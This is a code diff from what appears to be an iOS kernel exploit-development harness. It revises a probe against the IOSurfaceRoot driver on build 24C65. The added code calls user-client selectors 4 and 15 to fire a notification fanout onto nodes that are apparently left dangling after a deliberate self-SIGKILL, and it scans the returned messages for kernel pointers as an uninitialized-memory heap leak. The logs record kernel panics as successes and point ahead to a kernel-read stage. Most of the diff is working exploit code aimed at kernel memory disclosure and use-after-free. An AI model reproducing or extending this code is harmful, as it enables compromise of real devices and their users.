@@ -64,6 +64,14 @@ typedef kern_return_t (*p199_acall_t)(io_obj_t, uint32_t, mach_port_t,
                                      const void *, uint32_t,
                                      void *, uint32_t *,
                                      void *, uint32_t *);
+/* v5: sync scalar/struct method (IOConnectCallMethod) — the sel-4 attach
+   and the sel-15 decrement are SCALAR calls (RE: IOSURFACE_UC_SELECTOR_
+   TABLE_24C65.md Q2/Q3). */
+typedef kern_return_t (*p199_method_t)(io_obj_t, uint32_t,
+                                       const uint64_t *, uint32_t,
+                                       const void *, size_t,
+                                       uint64_t *, uint32_t *,
+                                       void *, size_t *);
 typedef CFTypeRef (*p199_create_t)(CFDictionaryRef);
 typedef uint32_t (*p199_getid_t)(CFTypeRef);
 typedef void (*p199_rel_t)(CFTypeRef);
@@ -74,7 +82,7 @@ typedef void (*p199_rel_t)(CFTypeRef);
 typedef void (*p199_ucv_t)(CFTypeRef);
 typedef int  (*p199_ucg_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v4-usetransition"
+#define P199_BUILD      @"p199-dangling-owner-v5-attach-sel15"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -89,6 +97,7 @@ static p199_getid_t   sGetID;
 static p199_rel_t     sRel;
 static p199_ucv_t     sInc, sDec;
 static p199_ucg_t     sGetUse;
+static p199_method_t  sMethod;
 
 static const char *p199_root = "IOSurfaceRoot";
 typedef struct { uint64_t a, b, c; } p199_in24_t;
@@ -131,15 +140,31 @@ static kern_return_t p199_regshape(io_obj_t c, uint32_t sel, const p199_in24_t *
 static kern_return_t p199_reg(io_obj_t c, uint32_t sel, const p199_in24_t *in, mach_port_t wp) {
     return p199_regshape(c, sel, in, 1, wp, YES);   /* v2: with send right */
 }
-/* drain one message from the wake port (300ms) — returns bytes or 0 */
-static mach_msg_size_t p199_drain(mach_port_t wp) {
+/* drain one message from the wake port (300ms) — returns bytes or 0.
+   v5: also captures msgh_id and scans the body for kernel-band qwords —
+   the fanout message carries the node's record words (five of which are
+   NEVER initialized by the register path: node+0x18..+0x48), so a band
+   hit in the body is the uninit-words heap oracle (external xref §109 #5). */
+static mach_msg_size_t p199_drain(mach_port_t wp, uint32_t *idOut, int *bandOut, uint64_t *firstBandQ) {
     struct { mach_msg_header_t h; uint8_t body[256]; } msg;
     memset(&msg, 0, sizeof msg);
     msg.h.msgh_local_port = wp;
     msg.h.msgh_size = sizeof msg;
     kern_return_t kr = mach_msg(&msg.h, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, sizeof msg,
                                 wp, 300, MACH_PORT_NULL);
-    return kr == KERN_SUCCESS ? msg.h.msgh_size : 0;
+    if (kr != KERN_SUCCESS) return 0;
+    if (idOut) *idOut = msg.h.msgh_id;
+    if (bandOut && firstBandQ) {
+        const uint64_t *qs = (const uint64_t *)msg.body;
+        for (size_t i = 0; i < sizeof msg.body / 8; i++) {
+            uint64_t q = qs[i], hi = q >> 32;
+            if (hi == 0xfffffe00 || (hi >= 0xffffffe0 && hi <= 0xffffffee) || (q >> 36) == 0xfffffff) {
+                if (!*bandOut) *firstBandQ = q;
+                (*bandOut)++;
+            }
+        }
+    }
+    return msg.h.msgh_size;
 }
 static CFTypeRef p199_mk_surf(void) {
     int32_t w = 64, h = 64;
@@ -170,11 +195,13 @@ static CFTypeRef p199_mk_surf(void) {
        LabLocalMilitaryNow() ?: @"?", P199_BUILD]);
     O([NSString stringWithFormat:@"machine %@  os %@", [LabDeviceProfile machine] ?: @"?",
        [LabDeviceProfile osversion] ?: @"?"]);
-    O(@"DANGLING-OWNER PROBE v4: A=clean fanout receipt (sel-17 register + the RE-proven USE-COUNT "
-      @"1->0 transition + wake-port drain). B (ARM-GATED p199_arm.txt)=register 8 nodes then SIGKILL "
-      @"self — the unclean death that skips the registry sweep. C (auto)=detect prior dangling marker "
-      @"+ provoke fanout (inc/dec churn). KERNEL PANIC = RECEIPT (.ips FIRST). One tap per "
-      @"force-quit. hasKread stays NO.");
+    O(@"DANGLING-OWNER PROBE v5: A=clean fanout receipt via the RE-proven recipe — sel-4 ATTACH {sid} "
+      @"(populates our connection's clients[] — the notifyOne validation), sel-17 async register, "
+      @"sel-15 DECREMENT {sid,0} (the only fanout call site in the kext), wake-port drain + message-body "
+      @"band scan (the uninit-record-words oracle). B (ARM-GATED p199_arm.txt)=register 8 nodes then "
+      @"SIGKILL self — the unclean death that skips the registry sweep. C (auto)=detect prior dangling "
+      @"marker + provoke the fanout (attach+decrement churn). KERNEL PANIC = RECEIPT (.ips FIRST). "
+      @"One tap per force-quit. hasKread stays NO.");
 
     NSFileManager *fm = [NSFileManager defaultManager];
     if ([fm fileExistsAtPath:[docs stringByAppendingPathComponent:@"p199_noarm.txt"]] &&
@@ -200,10 +227,12 @@ static CFTypeRef p199_mk_surf(void) {
     sInc    = (p199_ucv_t)dlsym(RTLD_DEFAULT, "IOSurfaceIncrementUseCount");
     sDec    = (p199_ucv_t)dlsym(RTLD_DEFAULT, "IOSurfaceDecrementUseCount");
     sGetUse = (p199_ucg_t)dlsym(RTLD_DEFAULT, "IOSurfaceGetUseCount");
+    sMethod = (p199_method_t)dlsym(iokit, "IOConnectCallMethod");
     O([NSString stringWithFormat:@"dlsym: match=%d svc=%d open=%d close=%d async=%d create=%d getid=%d "
-                                @"usecount(inc=%d dec=%d get=%d)",
+                                @"usecount(inc=%d dec=%d get=%d) method=%d",
         sMatch != NULL, sGetSvc != NULL, sOpen != NULL, sClose != NULL, sACall != NULL,
-        sCreate != NULL, sGetID != NULL, sInc != NULL, sDec != NULL, sGetUse != NULL]);
+        sCreate != NULL, sGetID != NULL, sInc != NULL, sDec != NULL, sGetUse != NULL,
+        sMethod != NULL]);
     if (!sMatch || !sGetSvc || !sOpen || !sACall || !sCreate || !sGetID || !sRel) {
         O(@"STOP: symbol resolution failed");
         if (lfd >= 0) close(lfd);
@@ -223,18 +252,26 @@ static CFTypeRef p199_mk_surf(void) {
                 CFTypeRef s = p199_mk_surf();
                 if (!s) continue;
                 uint32_t sid = sGetID(s);
-                /* v4: the RE-proven trigger is the USE-COUNT 1->0 transition
-                   (0xfffffe000a3ba3fc "became unused" -> fanout), not the
-                   object release — v3's release-only churn never fired it. */
-                if (sInc && sDec) { sInc(s); sDec(s); }
+                /* v5: the DETERMINISTIC provocation (RE Q3) — per fresh
+                   surface: sel-4 attach then sel-15 {sid, 0}. The decrement
+                   walks the root and fires the fanout (the only call site
+                   in the kext) onto ALL nodes incl. any dangling-owner
+                   ones. The v4 release/inc-dec churn never fired anything. */
+                if (sMethod) {
+                    uint64_t a1[1] = { sid }; uint32_t an = 0;
+                    uint8_t ab[64] = {0}; size_t abn = sizeof ab;
+                    sMethod(conn, 4, a1, 1, NULL, 0, NULL, &an, ab, &abn);
+                    uint64_t d15[2] = { sid, 0 }; uint32_t dn = 0;
+                    sMethod(conn, 15, d15, 2, NULL, 0, NULL, &dn, NULL, NULL);
+                }
                 sRel(s);
                 fired++;
                 usleep(20000);
             }
-            O([NSString stringWithFormat:@"  stage C churn: %d create/inc/dec/release cycles fired "
-                                      @"(each fires the fanout onto any dangling-owner nodes). Survived "
-                                      @"this tap => freed owner memory still coherent; re-tap re-rolls. "
-                                      @"Any kernel panic = receipt (pull .ips BEFORE rebooting).", fired]);
+            O([NSString stringWithFormat:@"  stage C churn: %d attach+decrement cycles fired (each fires "
+                                      @"the fanout onto any dangling-owner nodes). Survived this tap => "
+                                      @"freed owner memory still coherent; re-tap re-rolls. Any kernel "
+                                      @"panic = receipt (pull .ips BEFORE rebooting).", fired]);
             [[P007Board shared] recordReceipt:@"fanout_provocation"
                                       detail:@"stage C churn with use-count transitions onto prior dangling nodes"
                                      artifact:@"p199_dangling_log.txt"
@@ -256,6 +293,25 @@ static CFTypeRef p199_mk_surf(void) {
     CFTypeRef s = p199_mk_surf();
     uint32_t sid = s ? sGetID(s) : 0;
     O([NSString stringWithFormat:@"[surf] %@ sid=%u", s ? @"ok" : @"fail", sid]);
+    /* v5: THE ATTACH (RE Q2 — IOSURFACE_UC_SELECTOR_TABLE_24C65.md) — sel-4
+       is the cross-process attach path: sync IOConnectCallMethod(conn, 4,
+       scalar {sid}) constructs the IOSurfaceClient in OUR connection's
+       clients[] (the notifyOne validation index, the v4 no-message decode's
+       gate B) and pins the surface. The client-info struct it returns
+       includes the recorded userland VA — log it. */
+    uint64_t cin[1] = { sid };
+    uint64_t cout[8] = {0};
+    uint32_t coutN = 8;
+    uint8_t cinfo[64] = {0};
+    size_t cinfoN = sizeof cinfo;
+    kern_return_t kr4 = sMethod ? sMethod(conn, 4, cin, 1, NULL, 0, cout, &coutN, cinfo, &cinfoN)
+                                : (kern_return_t)0xe00002c7;
+    {
+        NSMutableString *hex = [NSMutableString string];
+        for (size_t i = 0; i < cinfoN && i < 32; i++) [hex appendFormat:@"%02x", cinfo[i]];
+        O([NSString stringWithFormat:@"[A] sel-4 attach {sid=%u} -> kr=%#x (client-info %zu bytes: %@)",
+           sid, (unsigned)kr4, cinfoN, hex.length ? hex : @"(none)"]);
+    }
     mach_port_t wp = p199_wake();
     /* v3: UNIQUE DUP KEY per registration (in[1] is the dup key per the
        RE; the v2 sweep's successful node wasn't removed by sel-18 and
@@ -284,34 +340,48 @@ static CFTypeRef p199_mk_surf(void) {
         O(@"[A] sweep already registered the node (shape-1 + send right = the v2 breakthrough) — using it");
     }
     if (anyRegistered && s) {
-        /* v4: THE RE-PROVEN TRIGGER — the fanout fires on the surface
-           USE-COUNT 1->0 "became unused" transition (0xfffffe000a3ba3fc ->
-           fanout 0xfffffe000a3cce30, RE T2), NOT on CFRelease. v3 released
-           the object and drained 1.5s: nothing — the transition never
-           happened because nothing ever INCREMENTED the use count.
-           inc-then-dec makes the 0->1->0 transition deterministically. */
-        if (sGetUse) O([NSString stringWithFormat:@"[A] use-count before: %d", sGetUse(s)]);
-        if (sInc && sDec) {
-            sInc(s);
-            if (sGetUse) O([NSString stringWithFormat:@"[A] use-count after inc: %d", sGetUse(s)]);
-            sDec(s);      /* became-unused -> fanout to EVERY registered node */
-            if (sGetUse) O([NSString stringWithFormat:@"[A] use-count after dec: %d (the 1->0 "
-                                                    @"transition fired the fanout)", sGetUse(s)]);
-        } else {
-            O(@"[A] use-count symbols UNAVAILABLE — falling back to release-only (the v3 shape)");
-        }
-        int got = 0;
-        for (int i = 0; i < 10 && !got; i++) got = p199_drain(wp) ? 1 : 0;
+        /* v5: THE TRIGGER (RE Q3) — sel-15, scalar {sid, 0}, is the
+           userland-reachable decrement: per-client CAS at client+0x90 ->
+           root walk -> the fanout (0xfffffe000a3ba510 — the ONLY fanout
+           call site in the kext). HONEST CORRECTION of v4: the userland
+           IOSurfaceIncrement/DecrementUseCount moved a framework-side
+           counter; the kernel use-count never moved and no transition
+           fired. sel-4 attach (the pin side) + sel-15 (the decrement) is
+           the deterministic 0->pinned->unused sequence. */
+        if (sGetUse) O([NSString stringWithFormat:@"[A] framework use-count (informational): %d", sGetUse(s)]);
+        uint64_t dec[2] = { sid, 0 };
+        uint32_t decOutN = 0;
+        kern_return_t kr15 = sMethod ? sMethod(conn, 15, dec, 2, NULL, 0, NULL, &decOutN, NULL, NULL)
+                                     : (kern_return_t)0xe00002c7;
+        O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 0} -> kr=%#x (the decrement -> became-unused "
+                                    @"-> fanout to EVERY registered node)", sid, (unsigned)kr15]);
+        int got = 0; uint32_t mid = 0; int band = 0; uint64_t bandQ = 0;
+        for (int i = 0; i < 10 && !got; i++) got = p199_drain(wp, &mid, &band, &bandQ) ? 1 : 0;
         if (got) {
-            O(@"=== CLEAN-FANOUT RECEIPT: notification received on the wake port — the notify "
-              @"machinery end-to-end on 24C65 (use-count transition -> fanout -> node port). ===");
+            O([NSString stringWithFormat:@"=== CLEAN-FANOUT RECEIPT: notification received on the wake "
+                                      @"port — msgh_id=0x%x — the notify machinery end-to-end on 24C65 "
+                                      @"(sel-4 attach -> sel-17 register -> sel-15 decrement -> fanout "
+                                      @"-> node port). EXPECTED msgh_id 0x35. ===", (unsigned)mid]);
             [[P007Board shared] recordReceipt:@"fanout_receipt"
-                                      detail:@"use-count 1->0 transition delivered a notification to a registered sel-17 node"
+                                      detail:[NSString stringWithFormat:@"sel-15 decrement delivered msgh_id 0x%x to a registered sel-17 node (attach+register+decrement recipe)", (unsigned)mid]
                                      artifact:@"p199_dangling_log.txt"
                                       source:@"p199"];
+            /* the uninit-words oracle: the record words node+0x18..+0x48 are
+               never initialized by the register path; a kernel-band qword in
+               the body = heap disclosure through the notification itself. */
+            O([NSString stringWithFormat:@"[A] message-body kernel-band qwords=%d first=0x%016llx — "
+                                        @"band>0 = the uninit-record-words heap oracle (xref §109 #5); "
+                                        @"hasKread stays NO until the kread32 gate.",
+               band, (unsigned long long)bandQ]);
+            if (band > 0) {
+                [[P007Board shared] recordReceipt:@"uninit_record_words_oracle"
+                                          detail:[NSString stringWithFormat:@"fanout message body carries kernel-band qwords (first=0x%llx)", (unsigned long long)bandQ]
+                                         artifact:@"p199_dangling_log.txt"
+                                          source:@"p199"];
+            }
         } else {
-            O(@"[A] no notification within 3s of the transition — next lever: the graphics-client "
-              @"attach path (the use-count is kernel-side; userland inc/dec may be a no-op)");
+            O(@"[A] no notification within 3s of the sel-15 decrement — decode next: sel-4 kr, sel-15 kr, "
+              @"and whether the register sweep's node survived (see dereg krs below)");
         }
         sRel(s);
         /* v4: dereg SHAPE SWEEP — sel-18 (remove-by-key) returned 2c2 on the
